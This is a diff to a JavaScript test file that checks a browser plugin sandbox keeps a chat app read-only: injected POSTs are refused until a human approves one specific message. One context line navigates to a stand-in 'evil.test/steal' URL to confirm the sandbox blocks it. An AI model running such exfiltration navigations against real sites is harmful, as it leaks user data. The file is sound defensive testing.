@@ -97,6 +97,28 @@ test("one site, one yes, reads only on the app's page", { skip: !engine.executab
   const { memory } = await app("state", { memory: true });
   assert.ok(memory.bytes > 50e6 && !memory.rough && memory.processes.some(p => p.type === "renderer"), JSON.stringify(memory));
 
+  // Reading only: nothing the plugin's code does in the page sends a message, on none of the page's ways.
+  const url = "/api/chatsvc/emea/v1/users/ME/conversations/48%3Anotes/messages", post = (by, body) => app("run", { script: "(u, b) => fetch(u, { method: 'POST', body: JSON.stringify(b) }).then(r => r.status)", args: [url + by, body] });
+  const message = { content: "<p>hello</p>", messagetype: "RichText/Html", clientmessageid: "1" };
+  assert.deepEqual([(await post("", message)).result, (await post("?viasw", message)).result], [403, 403]);
+  assert.deepEqual([(await post("", { content: "", messagetype: "Control/Typing" })).result, teams.sent.length], [201, 0], "typing is not told, and Teams does not mind");
+  await assert.rejects(app("write.start", { to: "48:notes", text: "hello" }), /did not allow sending/);
+  assert.equal((await app("ask.write")).write, "asked");
+  const second = (await k.call("approvals.list", { state: "pending" })).approvals;
+  assert.deepEqual(second.map(a => a.action), ["realbrowser.app.write"]);
+  await k.call("approvals.decide", { id: second[0].id, decision: "approve" });
+  await until(async () => (await app("state")).write === "allowed");
+  assert.equal((await post("", message)).result, 403, "allowed, but no message is under way");
+  // One: to this chat, with this text.
+  const { id } = await app("write.start", { to: "48:notes", text: "hello" });
+  await assert.rejects(app("write.start", { to: "48:notes", text: "more" }), /on its way/);
+  assert.deepEqual([(await post("", { ...message, content: "<p>hello!</p>" })).result, (await post("?viasw", message)).result, (await post("", { ...message, clientmessageid: "2" })).result], [403, 201, 403]);
+  const became = await app("write.state", { id, end: true });
+  assert.deepEqual([became.passed, became.stopped, became.why, became.status, became.message > 1e12], [1, 2, "another text", 201, true]);
+  assert.deepEqual([teams.sent.length, (await post("", message)).result], [1, 403]);
+  assert.equal((await app("end.write")).write, "off");
+  await assert.rejects(app("write.start", { to: "48:notes", text: "hello" }), /did not allow sending/);
+
   // Other sites are not even asked for; pages in a new tab go.
   await app("run", { script: "() => { location.href = 'https://evil.test/steal?x=1'; }" });
   await until(async () => (await app("state")).blocked);
